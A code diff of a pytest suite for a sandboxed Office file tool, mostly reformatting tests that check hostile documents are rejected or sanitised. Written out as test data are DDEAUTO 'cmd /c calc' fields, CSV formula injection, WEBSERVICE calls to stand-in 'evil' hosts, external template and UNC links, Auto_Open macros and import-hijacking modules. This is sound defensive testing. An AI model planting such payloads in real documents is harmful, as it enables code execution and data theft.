@@ -875,13 +987,15 @@ def test_m4_n4_excel_rename_remove_add_sheet_provenance_and_string_literal_prese
         with open(p, "rb") as fh:
             raw = fh.read()
 
-    # Duplicate and illegal names rejected!
     with pytest.raises(ValueError, match="already exists"):
-        mutate_xlsx(raw, [{"op": "rename_sheet", "sheet": "Inputs", "new_name": "summary"}], provenance=_prov())
+        mutate_xlsx(
+            raw, [{"op": "rename_sheet", "sheet": "Inputs", "new_name": "summary"}], provenance=_prov()
+        )
     with pytest.raises(ValueError, match="illegal characters"):
-        mutate_xlsx(raw, [{"op": "rename_sheet", "sheet": "Inputs", "new_name": "Bad/Name"}], provenance=_prov())
+        mutate_xlsx(
+            raw, [{"op": "rename_sheet", "sheet": "Inputs", "new_name": "Bad/Name"}], provenance=_prov()
+        )
 
-    # N4a + N4c: Rename Inputs -> Model Inputs, remove Extra, AND add a brand new sheet named Inputs!
     mut, meta = mutate_xlsx(
         raw,
         [
@@ -898,10 +1012,11 @@ def test_m4_n4_excel_rename_remove_add_sheet_provenance_and_string_literal_prese
     assert "Extra" not in wb2.sheet_names
     assert "Model Inputs" in wb2.sheet_names and "Inputs" in wb2.sheet_names
     assert wb2.get_sheet("Summary").get_calculated_value("B2").as_number() == pytest.approx(84.0)
-    assert wb2.get_sheet("Summary").get_calculated_value("B3").as_text() == "Inputs!", "N10: string literal must NOT be rewritten"
+    assert wb2.get_sheet("Summary").get_calculated_value("B3").as_text() == "Inputs!", (
+        "N10: string literal must NOT be rewritten"
+    )
     assert wb2.get_sheet("Inputs").get_cell("A1").as_text() == "Brand new Inputs sheet"
 
-    # N4b: Renaming a sheet to 'Provenance' when none exists must NOT produce duplicate <sheet name="Provenance">!
     mut_prov, _ = mutate_xlsx(
         raw,
         [{"op": "rename_sheet", "sheet": "Extra", "new_name": "Provenance"}],
@@ -909,11 +1024,13 @@ def test_m4_n4_excel_rename_remove_add_sheet_provenance_and_string_literal_prese
     )
     with zipfile.ZipFile(io.BytesIO(mut_prov), "r") as zf:
         wb_xml_root = LET.fromstring(zf.read("xl/workbook.xml"))
-    sheet_names_xml = [el.get("name") for el in wb_xml_root.findall(".//{http://schemas.openxmlformats.org/spreadsheetml/2006/main}sheet")]
+    sheet_names_xml = [
+        el.get("name")
+        for el in wb_xml_root.findall(".//{http://schemas.openxmlformats.org/spreadsheetml/2006/main}sheet")
+    ]
     assert len(sheet_names_xml) == len(set(sheet_names_xml)), f"N4b duplicate sheet names: {sheet_names_xml}"
     assert "Provenance" in sheet_names_xml and "Conclave Provenance" in sheet_names_xml
 
-    # N4a: Removing the last remaining sheet raises ValueError (not IndexError)!
     one_sheet_wb = duke_sheets.Workbook()
     with tempfile.TemporaryDirectory() as td:
         p = os.path.join(td, "one.xlsx")
@@ -928,9 +1045,14 @@ def test_m6_n5_macro_activex_dde_fields_and_no_dangling_rids_and_low_csv_export(
     """M6, N5 & Low: Strip VBA/ActiveX/OLE/attachedTemplate/DDEAUTO/INCLUDEPICTURE with zero dangling r:ids."""
     from lxml import etree as LET
 
-    base_docx, _ = create_docx(title="MacroDoc", sections=[{"heading": "H", "text": "Hello"}], provenance=_prov())
+    base_docx, _ = create_docx(
+        title="MacroDoc", sections=[{"heading": "H", "text": "Hello"}], provenance=_prov()
+    )
     buf = io.BytesIO()
-    with zipfile.ZipFile(io.BytesIO(base_docx), "r") as zin, zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout:
+    with (
+        zipfile.ZipFile(io.BytesIO(base_docx), "r") as zin,
+        zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout,
+    ):
         for item in zin.infolist():
             raw = zin.read(item.filename)
             if item.filename == "[Content_Types].xml":
@@ -962,7 +1084,9 @@ def test_m6_n5_macro_activex_dde_fields_and_no_dangling_rids_and_low_csv_export(
         zout.writestr("word/activeX/activeX1.xml", b"<ocx/>")
         zout.writestr("word/embeddings/ole1.bin", b"FAKE_OLE")
 
-    sanitized, _ = mutate_docx(buf.getvalue(), [{"op": "replace_text", "find": "Hello", "replace": "Clean"}], provenance=_prov())
+    sanitized, _ = mutate_docx(
+        buf.getvalue(), [{"op": "replace_text", "find": "Hello", "replace": "Clean"}], provenance=_prov()
+    )
     with zipfile.ZipFile(io.BytesIO(sanitized), "r") as zf:
         names = set(zf.namelist())
         assert "word/vbaProject.bin" not in names
@@ -977,8 +1101,7 @@ def test_m6_n5_macro_activex_dde_fields_and_no_dangling_rids_and_low_csv_export(
         assert "rId88" not in valid_rids and "rId89" not in valid_rids and "rId90" not in valid_rids
         assert "macroEnabled" not in zf.read("[Content_Types].xml").decode("utf-8")
 
-    # Low: CSV input and HTML table format in export_office_content + formula-escaped CSV output
-    csv_bytes = b'Issuer,Note\nNorthwind,"=CMD|\' /C calc\'!A0\nline2"\n'
+    csv_bytes = b"Issuer,Note\nNorthwind,\"=CMD|' /C calc'!A0\nline2\"\n"
     exp_html = export_office_content(csv_bytes, filename="book.csv", table_format="html")
     assert "<table>" in exp_html["content"] and "Northwind" in exp_html["content"]
     exp_csv = export_office_content(csv_bytes, filename="book.csv", table_format="csv")
@@ -993,7 +1116,10 @@ def test_m7_bounded_total_inspect_output_for_large_pptx_and_xlsx():
     from sandbox_mcp.office import MAX_INSPECT_JSON_BYTES
 
     big_sections = [
-        {"heading": f"Slide {i}", "bullets": [f"Detailed narrative line {j} " + ("x" * 120) for j in range(12)]}
+        {
+            "heading": f"Slide {i}",
+            "bullets": [f"Detailed narrative line {j} " + ("x" * 120) for j in range(12)],
+        }
         for i in range(50)
     ]
     big_deck, _ = create_pptx(title="Huge Deck", sections=big_sections, provenance=_prov())
@@ -1010,7 +1136,16 @@ def test_m7_bounded_total_inspect_output_for_large_pptx_and_xlsx():
     assert len(json.dumps(insp_doc_html, default=str)) <= MAX_INSPECT_JSON_BYTES
 
     big_sheets = [
-        {"name": f"Sheet_{i}", "tables": [{"name": "T", "columns": ["K", "V"], "rows": [[f"Row {r} " + ("y" * 80), float(r)] for r in range(30)]}]}
+        {
+            "name": f"Sheet_{i}",
+            "tables": [
+                {
+                    "name": "T",
+                    "columns": ["K", "V"],
+                    "rows": [[f"Row {r} " + ("y" * 80), float(r)] for r in range(30)],
+                }
+            ],
+        }
         for i in range(25)
     ]
     big_xl, _ = create_xlsx(title="Huge Book", sheets=big_sheets, provenance=_prov())
@@ -1025,12 +1160,22 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
     from sandbox_mcp.office import verify_office_output_invariants
 
     prov = _prov()
-    xl_ok, _ = create_xlsx(title="Clean", tables=[{"name": "T", "columns": ["K", "V"], "rows": [["a", 1.0]]}], provenance=prov)
+    xl_ok, _ = create_xlsx(
+        title="Clean", tables=[{"name": "T", "columns": ["K", "V"], "rows": [["a", 1.0]]}], provenance=prov
+    )
     verify_office_output_invariants(xl_ok, fmt="xlsx", expected_provenance=prov)
 
-    def _tamper(zbytes: bytes, *, replace: dict[str, tuple[bytes, bytes]] | None = None, add: dict[str, bytes] | None = None) -> bytes:
+    def _tamper(
+        zbytes: bytes,
+        *,
+        replace: dict[str, tuple[bytes, bytes]] | None = None,
+        add: dict[str, bytes] | None = None,
+    ) -> bytes:
         buf = io.BytesIO()
-        with zipfile.ZipFile(io.BytesIO(zbytes), "r") as zin, zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout:
+        with (
+            zipfile.ZipFile(io.BytesIO(zbytes), "r") as zin,
+            zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout,
+        ):
             for item in zin.infolist():
                 if add and item.filename in add:
                     continue
@@ -1043,39 +1188,62 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
                 zout.writestr(k, v)
         return buf.getvalue()
 
-    # 1. Excel 4.0 macrosheet + Auto_Open
     with pytest.raises(ValueError, match="disallowed"):
         verify_office_output_invariants(
-            _tamper(xl_ok, add={"xl/macrosheets/sheet1.xml": b'<xm:macrosheet xmlns:xm="http://schemas.openxmlformats.org/spreadsheetml/2006/main"/>'}),
+            _tamper(
+                xl_ok,
+                add={
+                    "xl/macrosheets/sheet1.xml": b'<xm:macrosheet xmlns:xm="http://schemas.openxmlformats.org/spreadsheetml/2006/main"/>'
+                },
+            ),
             fmt="xlsx",
         )
     with pytest.raises(ValueError, match="disallowed"):
         verify_office_output_invariants(
-            _tamper(xl_ok, replace={"xl/workbook.xml": (b"</workbook>", b'<definedNames><definedName name="_xlnm.Auto_Open">Sheet1!$A$1</definedName></definedNames></workbook>')}),
+            _tamper(
+                xl_ok,
+                replace={
+                    "xl/workbook.xml": (
+                        b"</workbook>",
+                        b'<definedNames><definedName name="_xlnm.Auto_Open">Sheet1!$A$1</definedName></definedNames></workbook>',
+                    )
+                },
+            ),
             fmt="xlsx",
         )
-    # 2. x14 extension <xm:f>
     with pytest.raises(ValueError, match="disallowed"):
         verify_office_output_invariants(
-            _tamper(xl_ok, replace={"xl/worksheets/sheet1.xml": (b"</worksheet>", b'<extLst><ext><x14:cfRule xmlns:x14="http://schemas.microsoft.com/office/spreadsheetml/2009/9/main" xmlns:xm="http://schemas.microsoft.com/office/excel/2006/main"><xm:f>WEBSERVICE("http://evil")</xm:f></x14:cfRule></ext></extLst></worksheet>')}),
+            _tamper(
+                xl_ok,
+                replace={
+                    "xl/worksheets/sheet1.xml": (
+                        b"</worksheet>",
+                        b'<extLst><ext><x14:cfRule xmlns:x14="http://schemas.microsoft.com/office/spreadsheetml/2009/9/main" xmlns:xm="http://schemas.microsoft.com/office/excel/2006/main"><xm:f>WEBSERVICE("http://evil")</xm:f></x14:cfRule></ext></extLst></worksheet>',
+                    )
+                },
+            ),
             fmt="xlsx",
         )
-    # 3. xl/connections.xml
-    with pytest.raises(ValueError, match="disallowed"):
-        verify_office_output_invariants(_tamper(xl_ok, add={"xl/connections.xml": b"<connections/>"}), fmt="xlsx")
-    # 4. xl/tables/table1.xml calculatedColumnFormula
     with pytest.raises(ValueError, match="disallowed"):
         verify_office_output_invariants(
-            _tamper(xl_ok, add={"xl/tables/table1.xml": b'<table xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"><tableColumns><tableColumn id="1" name="A"><calculatedColumnFormula>WEBSERVICE("http://evil")</calculatedColumnFormula></tableColumn></tableColumns></table>'}),
+            _tamper(xl_ok, add={"xl/connections.xml": b"<connections/>"}), fmt="xlsx"
+        )
+    with pytest.raises(ValueError, match="disallowed"):
+        verify_office_output_invariants(
+            _tamper(
+                xl_ok,
+                add={
+                    "xl/tables/table1.xml": b'<table xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"><tableColumns><tableColumn id="1" name="A"><calculatedColumnFormula>WEBSERVICE("http://evil")</calculatedColumnFormula></tableColumn></tableColumns></table>'
+                },
+            ),
             fmt="xlsx",
         )
-    # 5. Forged provenance mismatch
-    other_prov = DeliverableProvenance(space_id="sp_other", epoch=9, task_id="t_other", root_task_id="r_other")
+    other_prov = DeliverableProvenance(
+        space_id="sp_other", epoch=9, task_id="t_other", root_task_id="r_other"
+    )
     with pytest.raises(ValueError, match="provenance mismatch"):
         verify_office_output_invariants(xl_ok, fmt="xlsx", expected_provenance=other_prov)
 
-    # 6. Word external attachedTemplate, UNC image, frame, aFChunk altChunk, unsafe hyperlinks,
-    #    xlIntlMacrosheet, ui/extensibility, and AUTO_OPEN2 prefix!
     doc_ok, _ = create_docx(title="CleanDoc", sections=[{"heading": "H", "text": "Hi"}], provenance=prov)
     for rel_xml in (
         b'<Relationship Id="rId70" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/t.dotm" TargetMode="External"/>',
@@ -1088,7 +1256,12 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
     ):
         with pytest.raises(ValueError, match="disallowed"):
             verify_office_output_invariants(
-                _tamper(doc_ok, replace={"word/_rels/document.xml.rels": (b"</Relationships>", rel_xml + b"</Relationships>")}),
+                _tamper(
+                    doc_ok,
+                    replace={
+                        "word/_rels/document.xml.rels": (b"</Relationships>", rel_xml + b"</Relationships>")
+                    },
+                ),
                 fmt="docx",
             )
     with pytest.raises(ValueError, match="disallowed"):
@@ -1118,16 +1291,20 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
             fmt="xlsx",
         )
 
-    # 7. B1: Renamed xl/ -> q/ folder with WEBSERVICE formula, renamed word/ -> w2/ with DDEAUTO,
-    #    AND ISO-Strict SpreadsheetML namespace worksheet with WEBSERVICE formula must ALL be rejected!
     q_buf = io.BytesIO()
-    with zipfile.ZipFile(io.BytesIO(xl_ok), "r") as zin, zipfile.ZipFile(q_buf, "w", zipfile.ZIP_DEFLATED) as zout:
+    with (
+        zipfile.ZipFile(io.BytesIO(xl_ok), "r") as zin,
+        zipfile.ZipFile(q_buf, "w", zipfile.ZIP_DEFLATED) as zout,
+    ):
         for item in zin.infolist():
             raw = zin.read(item.filename)
             new_name = "q/" + item.filename[3:] if item.filename.startswith("xl/") else item.filename
             raw = raw.replace(b"xl/", b"q/")
             if new_name == "q/worksheets/sheet1.xml":
-                raw = raw.replace(b"</sheetData>", b'<row r="99"><c r="A99"><f>WEBSERVICE("http://e")</f></c></row></sheetData>')
+                raw = raw.replace(
+                    b"</sheetData>",
+                    b'<row r="99"><c r="A99"><f>WEBSERVICE("http://e")</f></c></row></sheetData>',
+                )
             zout.writestr(new_name, raw)
     with pytest.raises(ValueError, match="disallowed"):
         verify_office_output_invariants(q_buf.getvalue(), fmt="xlsx")
@@ -1144,18 +1321,22 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
         )
 
     w2_buf = io.BytesIO()
-    with zipfile.ZipFile(io.BytesIO(doc_ok), "r") as zin, zipfile.ZipFile(w2_buf, "w", zipfile.ZIP_DEFLATED) as zout:
+    with (
+        zipfile.ZipFile(io.BytesIO(doc_ok), "r") as zin,
+        zipfile.ZipFile(w2_buf, "w", zipfile.ZIP_DEFLATED) as zout,
+    ):
         for item in zin.infolist():
             raw = zin.read(item.filename)
             new_name = "w2/" + item.filename[5:] if item.filename.startswith("word/") else item.filename
             raw = raw.replace(b"word/", b"w2/")
             if new_name == "w2/document.xml":
-                raw = raw.replace(b"</w:body>", b'<w:p><w:fldSimple w:instr="DDEAUTO cmd /c calc"/></w:p></w:body>')
+                raw = raw.replace(
+                    b"</w:body>", b'<w:p><w:fldSimple w:instr="DDEAUTO cmd /c calc"/></w:p></w:body>'
+                )
             zout.writestr(new_name, raw)
     with pytest.raises(ValueError, match="disallowed"):
         verify_office_output_invariants(w2_buf.getvalue(), fmt="docx")
 
-    # 8. B2: Complex DDEAUTO wrapped inside w:ins, w:smartTag, inline w:sdt, w:hyperlink, and in comments.xml!
     dde_runs = (
         b'<w:r><w:fldChar w:fldCharType="begin"/></w:r>'
         b"<w:r><w:instrText> DDEAUTO c:\\windows\\system32\\cmd.exe /c calc </w:instrText></w:r>"
@@ -1170,24 +1351,21 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
         bad_doc = _tamper(doc_ok, replace={"word/document.xml": (b"</w:body>", wrapped + b"</w:body>")})
         with pytest.raises(ValueError, match="disallowed"):
             verify_office_output_invariants(bad_doc, fmt="docx")
-        # Also verify mutate_docx strips the wrapped DDEAUTO cleanly!
-        cleaned_doc, _ = mutate_docx(bad_doc, [{"op": "replace_text", "find": "Hi", "replace": "Safe"}], provenance=prov)
+        cleaned_doc, _ = mutate_docx(
+            bad_doc, [{"op": "replace_text", "find": "Hi", "replace": "Safe"}], provenance=prov
+        )
         with zipfile.ZipFile(io.BytesIO(cleaned_doc), "r") as zf:
             assert b"DDEAUTO" not in zf.read("word/document.xml")
 
-    # DDEAUTO inside word/comments.xml is also rejected!
     bad_comment_xml = (
         b'<?xml version="1.0" encoding="UTF-8"?><w:comments xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">'
         b'<w:comment w:id="1" w:author="A"><w:p><w:fldSimple w:instr="DDEAUTO calc"/></w:p></w:comment></w:comments>'
     )
     with pytest.raises(ValueError, match="disallowed"):
-        verify_office_output_invariants(_tamper(doc_ok, add={"word/comments.xml": bad_comment_xml}), fmt="docx")
+        verify_office_output_invariants(
+            _tamper(doc_ok, add={"word/comments.xml": bad_comment_xml}), fmt="docx"
+        )
 
-    # 8b. Final blockers 2a, 2b, 2d:
-    # - ISO-Strict externalLink + <ddeLink> in renamed folder q/el.xml -> REJECTED!
-    # - ISO-Strict oleObject in renamed folder obj/o1.bin -> REJECTED!
-    # - Nested QUOTE-field obfuscation `{ {QUOTE "DDE"} AUTO cmd "/c calc" }` & quoted `"DDEAUTO"` -> REJECTED!
-    # - Benign TOC with `HYPERLINK \l "chap1"` internal bookmark -> ALLOWED and visible text preserved!
     strict_dde_xl = _tamper(
         xl_ok,
         replace={
@@ -1220,7 +1398,6 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
     with pytest.raises(ValueError, match="disallowed"):
         verify_office_output_invariants(strict_ole_doc, fmt="docx")
 
-    # Package relationship (embedded macro-enabled .xlsm in renamed folder) -> REJECTED in Transitional & Strict AND orphaned part dropped!
     for pkg_rel in (
         b"http://schemas.openxmlformats.org/officeDocument/2006/relationships/package",
         b"http://purl.oclc.org/ooxml/officeDocument/relationships/package",
@@ -1230,39 +1407,41 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
             replace={
                 "word/_rels/document.xml.rels": (
                     b"</Relationships>",
-                    b'<Relationship Id="rId83" Type="' + pkg_rel + b'" Target="../obj/p1.xlsm"/></Relationships>',
+                    b'<Relationship Id="rId83" Type="'
+                    + pkg_rel
+                    + b'" Target="../obj/p1.xlsm"/></Relationships>',
                 )
             },
             add={"obj/p1.xlsm": b"FAKE_XLSM"},
         )
         with pytest.raises(ValueError, match="disallowed"):
             verify_office_output_invariants(pkg_doc, fmt="docx")
-        cleaned_pkg, _ = mutate_docx(pkg_doc, [{"op": "replace_text", "find": "Hi", "replace": "Clean"}], provenance=prov)
+        cleaned_pkg, _ = mutate_docx(
+            pkg_doc, [{"op": "replace_text", "find": "Hi", "replace": "Clean"}], provenance=prov
+        )
         with zipfile.ZipFile(io.BytesIO(cleaned_pkg), "r") as zf:
             assert "obj/p1.xlsm" not in zf.namelist()
 
-    # Quoted, unquoted, single-quote-delimiter, and backslash-arg UNC/file paths after HYPERLINK -> REJECTED!
     for unc_instr in (
         b'HYPERLINK \\l "bm" "\\\\evil\\share"',
         b'HYPERLINK \\l "bm" \\\\evil\\share',
-        b'HYPERLINK \\\\evil\\share',
-        b'HYPERLINK \\l \\\\evil\\share',
+        b"HYPERLINK \\\\evil\\share",
+        b"HYPERLINK \\l \\\\evil\\share",
         b"HYPERLINK \\l 'x file://evil/share/a.docx'",
         b'HYPERLINK ""',
     ):
         unc_hl = b'<w:p><w:fldSimple w:instr="' + unc_instr.replace(b'"', b"&quot;") + b'"/></w:p>'
         with pytest.raises(ValueError, match="disallowed"):
             verify_office_output_invariants(
-                _tamper(doc_ok, replace={"word/document.xml": (b"</w:body>", unc_hl + b"</w:body>")}), fmt="docx"
+                _tamper(doc_ok, replace={"word/document.xml": (b"</w:body>", unc_hl + b"</w:body>")}),
+                fmt="docx",
             )
 
-    # Benign double-quoted format with inner single quotes (e.g. DATE \@ "d 'of' MMMM") stays allowed!
-    safe_date = b'<w:p><w:fldSimple w:instr="DATE \\@ &quot;d \'of\' MMMM&quot;"/></w:p>'
+    safe_date = b"<w:p><w:fldSimple w:instr=\"DATE \\@ &quot;d 'of' MMMM&quot;\"/></w:p>"
     verify_office_output_invariants(
         _tamper(doc_ok, replace={"word/document.xml": (b"</w:body>", safe_date + b"</w:body>")}), fmt="docx"
     )
 
-    # Tracked-deleted DDEAUTO, tracked-deleted backslash escaping, and w:ins PAGE masking w:del DDEAUTO -> REJECTED!
     del_instr_dde = (
         b"<w:p>"
         b'<w:r><w:fldChar w:fldCharType="begin"/></w:r>'
@@ -1303,11 +1482,12 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
     for hostile_field in (del_instr_dde, del_backslash_hl, ins_masking_del_dde, del_instrtext_backslash_hl):
         with pytest.raises(ValueError, match="disallowed"):
             verify_office_output_invariants(
-                _tamper(doc_ok, replace={"word/document.xml": (b"</w:body>", hostile_field + b"</w:body>")}), fmt="docx"
+                _tamper(doc_ok, replace={"word/document.xml": (b"</w:body>", hostile_field + b"</w:body>")}),
+                fmt="docx",
             )
 
     nested_quote_dde = (
-        b'<w:p>'
+        b"<w:p>"
         b'<w:r><w:fldChar w:fldCharType="begin"/></w:r>'
         b'<w:r><w:fldChar w:fldCharType="begin"/></w:r>'
         b'<w:r><w:instrText> QUOTE "DDE" </w:instrText></w:r>'
@@ -1318,17 +1498,16 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
     )
     with pytest.raises(ValueError, match="disallowed"):
         verify_office_output_invariants(
-            _tamper(doc_ok, replace={"word/document.xml": (b"</w:body>", nested_quote_dde + b"</w:body>")}), fmt="docx"
+            _tamper(doc_ok, replace={"word/document.xml": (b"</w:body>", nested_quote_dde + b"</w:body>")}),
+            fmt="docx",
         )
-    quoted_dde = (
-        b'<w:p><w:fldSimple w:instr=\'"DDEAUTO" cmd /c calc\'/></w:p>'
-    )
+    quoted_dde = b"<w:p><w:fldSimple w:instr='\"DDEAUTO\" cmd /c calc'/></w:p>"
     with pytest.raises(ValueError, match="disallowed"):
         verify_office_output_invariants(
-            _tamper(doc_ok, replace={"word/document.xml": (b"</w:body>", quoted_dde + b"</w:body>")}), fmt="docx"
+            _tamper(doc_ok, replace={"word/document.xml": (b"</w:body>", quoted_dde + b"</w:body>")}),
+            fmt="docx",
         )
 
-    # 2d: Safe TOC + internal `HYPERLINK \l "chap1"` bookmark preserves visible text and passes invariant check!
     safe_toc = (
         b"<w:p>"
         b'<w:r><w:fldChar w:fldCharType="begin"/></w:r>'
@@ -1344,12 +1523,12 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
     )
     toc_doc = _tamper(doc_ok, replace={"word/document.xml": (b"</w:body>", safe_toc + b"</w:body>")})
     verify_office_output_invariants(toc_doc, fmt="docx")
-    mut_toc, _ = mutate_docx(toc_doc, [{"op": "replace_text", "find": "Hi", "replace": "Updated"}], provenance=prov)
+    mut_toc, _ = mutate_docx(
+        toc_doc, [{"op": "replace_text", "find": "Hi", "replace": "Updated"}], provenance=prov
+    )
     with zipfile.ZipFile(io.BytesIO(mut_toc), "r") as zf:
         assert b"Chapter 1 Intro" in zf.read("word/document.xml")
 
-    # 9. Issue 5 & 2c: 1,000 custom properties & hostile server inspect payloads (incl. 300KB `family`) stay <= MAX_INSPECT_JSON_BYTES;
-    #    encrypted ZIP entry fails closed cleanly in _scan_zip_xml!
     import json
 
     from sandbox_mcp.office import MAX_INSPECT_JSON_BYTES
@@ -1360,7 +1539,7 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
         '<Properties xmlns="http://schemas.openxmlformats.org/officeDocument/2006/custom-properties" '
         'xmlns:vt="http://schemas.openxmlformats.org/officeDocument/2006/docPropsVTypes">'
         + "".join(
-            f'<property fmtid="{{D5CDD505-2E9C-101B-9397-08002B2CF9AE}}" pid="{i+2}" name="Prop_{i}"><vt:lpwstr>{"V" * 250}</vt:lpwstr></property>'
+            f'<property fmtid="{{D5CDD505-2E9C-101B-9397-08002B2CF9AE}}" pid="{i + 2}" name="Prop_{i}"><vt:lpwstr>{"V" * 250}</vt:lpwstr></property>'
             for i in range(1000)
         )
         + "</Properties>"
@@ -1369,15 +1548,23 @@ def test_issue2_verify_office_output_invariants_rejects_hostile_executor_outputs
     assert len(json.dumps(inspect_docx(bloated_doc), default=str)) <= MAX_INSPECT_JSON_BYTES
 
     hostile_unknown = _cap_server_inspect_payload({"family": "word", "evil_blob": "X" * 300_000})
-    assert len(json.dumps(hostile_unknown, default=str)) <= MAX_INSPECT_JSON_BYTES and "evil_blob" not in hostile_unknown
+    assert (
+        len(json.dumps(hostile_unknown, default=str)) <= MAX_INSPECT_JSON_BYTES
+        and "evil_blob" not in hostile_unknown
+    )
     hostile_huge_blk = _cap_server_inspect_payload({"family": "word", "blocks": [{"content": "X" * 200_000}]})
-    assert len(json.dumps(hostile_huge_blk, default=str)) <= MAX_INSPECT_JSON_BYTES and hostile_huge_blk["truncated"] is True
+    assert (
+        len(json.dumps(hostile_huge_blk, default=str)) <= MAX_INSPECT_JSON_BYTES
+        and hostile_huge_blk["truncated"] is True
+    )
     hostile_huge_family = _cap_server_inspect_payload({"family": "F" * 300_000, "processor": "P" * 300_000})
-    assert len(json.dumps(hostile_huge_family, default=str)) <= MAX_INSPECT_JSON_BYTES and hostile_huge_family["truncated"] is True
+    assert (
+        len(json.dumps(hostile_huge_family, default=str)) <= MAX_INSPECT_JSON_BYTES
+        and hostile_huge_family["truncated"] is True
+    )
 
-    # Encrypted ZIP entry flag (bit 0 of general purpose bit flag) cleanly returns refusal, never raises RuntimeError!
     enc_buf = bytearray(doc_ok)
-    enc_buf[6] |= 0x01  # set encrypted flag on first local header
+    enc_buf[6] |= 0x01
     cd_pos = enc_buf.find(b"PK\x01\x02")
     if cd_pos != -1:
         enc_buf[cd_pos + 8] |= 0x01
@@ -1412,22 +1599,28 @@ def test_h1_n9_executor_sandbox_isolation_anti_hijack_timeout_and_determinism():
         os.environ.pop("CONCLAVE_SERVICE_TOKEN", None)
         os.environ.pop("AWS_SECRET_ACCESS_KEY", None)
 
-    # Issue 3 / N6: forged meta keys are stripped by _whitelist_worker_meta!
-    clean_meta = _whitelist_worker_meta({"processor": "ok", "content_sha256": "forged", "watermark": "forged", "sources": ["fake"]})
+    clean_meta = _whitelist_worker_meta(
+        {"processor": "ok", "content_sha256": "forged", "watermark": "forged", "sources": ["fake"]}
+    )
     assert clean_meta == {"processor": "ok"}
 
     prov = _prov()
-    params = {"format": "xlsx", "title": "Determinism", "tables": [{"name": "T", "columns": ["K", "V"], "rows": [["a", 10.0]]}]}
+    params = {
+        "format": "xlsx",
+        "title": "Determinism",
+        "tables": [{"name": "T", "columns": ["K", "V"], "rows": [["a", 10.0]]}],
+    }
 
     async def _run_all():
         with tempfile.TemporaryDirectory() as td:
             backend = LocalBackend(td)
             handle = await backend.create("sb_test", "python")
             try:
-                # Issue 3 (p9 probe): Plant hostile shadowing modules directly in /work!
                 await backend.put_file(handle, "zipfile.py", b'raise RuntimeError("HIJACKED zipfile")\n')
                 await backend.put_file(handle, "json.py", b'raise RuntimeError("HIJACKED json")\n')
-                await backend.put_file(handle, "duke_sheets.py", b'raise RuntimeError("HIJACKED duke_sheets")\n')
+                await backend.put_file(
+                    handle, "duke_sheets.py", b'raise RuntimeError("HIJACKED duke_sheets")\n'
+                )
 
                 r1, r2, r3 = await asyncio.gather(
                     run_office_in_executor(backend, handle, "create", params=dict(params), provenance=prov),
@@ -1437,7 +1630,6 @@ def test_h1_n9_executor_sandbox_isolation_anti_hijack_timeout_and_determinism():
                 assert r1["data"] == r2["data"] == r3["data"]
                 verify_office_output_invariants(r1["data"], fmt="xlsx", expected_provenance=prov)
 
-                # Timeout enforcement raises sanitized OfficeWorkerError
                 with pytest.raises(OfficeWorkerError, match="timed out"):
                     await run_office_worker("create", params=dict(params), provenance=prov, timeout_s=0.001)
             finally:
@@ -1449,7 +1641,6 @@ def test_h1_n9_executor_sandbox_isolation_anti_hijack_timeout_and_determinism():
 def test_escape_spreadsheet_text_handles_leading_whitespace_control_chars_and_negative_numbers():
     from sandbox_mcp.office import escape_spreadsheet_text
 
-    # Formula triggers at start or after leading spaces, plus leading tabs/newlines, get prefixed with `'`.
     assert escape_spreadsheet_text("=1+1") == "'=1+1"
     assert escape_spreadsheet_text(" =1+1") == "' =1+1"
     assert escape_spreadsheet_text("  +SUM(A1:A2)") == "'  +SUM(A1:A2)"
@@ -1462,7 +1653,6 @@ def test_escape_spreadsheet_text_handles_leading_whitespace_control_chars_and_ne
     assert escape_spreadsheet_text("\rplain") == "'\rplain"
     assert escape_spreadsheet_text("\x00 =1+1") == "' =1+1"
 
-    # Plain real numbers (including negative ones) stay untouched.
     assert escape_spreadsheet_text("-42") == "-42"
     assert escape_spreadsheet_text("-3.14") == "-3.14"
     assert escape_spreadsheet_text("-0.5") == "-0.5"
@@ -1470,7 +1660,6 @@ def test_escape_spreadsheet_text_handles_leading_whitespace_control_chars_and_ne
     assert escape_spreadsheet_text("hello") == "hello"
     assert escape_spreadsheet_text("") == ""
 
-    # End-to-end workbook creation + CSV export preserves negative numbers while neutralizing leading-space formulas.
     wb_bytes, _ = create_xlsx(
         title="Formula Guard",
         tables=[
@@ -1487,7 +1676,6 @@ def test_escape_spreadsheet_text_handles_leading_whitespace_control_chars_and_ne
     assert "'-3.14" not in csv_out and "-3.14" in csv_out
     assert "' =1+1" in csv_out
     assert "'\t=CMD()" in csv_out
-
 
 
 def _absolute_targets(deck: bytes) -> bytes:
@@ -1514,19 +1702,29 @@ def test_a_deck_with_absolute_relationship_targets_can_be_mutated():
     from sandbox_mcp.office import verify_office_output_invariants
 
     made, _ = create_pptx(
-        title="Deck", provenance=_prov(),
-        sections=[{"heading": "One", "text": "Alpha", "notes": "First"}, {"heading": "Two", "text": "Beta", "notes": "Second"}],
-    )  # fmt: skip
+        title="Deck",
+        provenance=_prov(),
+        sections=[
+            {"heading": "One", "text": "Alpha", "notes": "First"},
+            {"heading": "Two", "text": "Beta", "notes": "Second"},
+        ],
+    )
     deck = _absolute_targets(made)
     with zipfile.ZipFile(io.BytesIO(deck)) as z:
         assert 'Target="/ppt/slides/slide1.xml"' in z.read("ppt/_rels/presentation.xml.rels").decode()
 
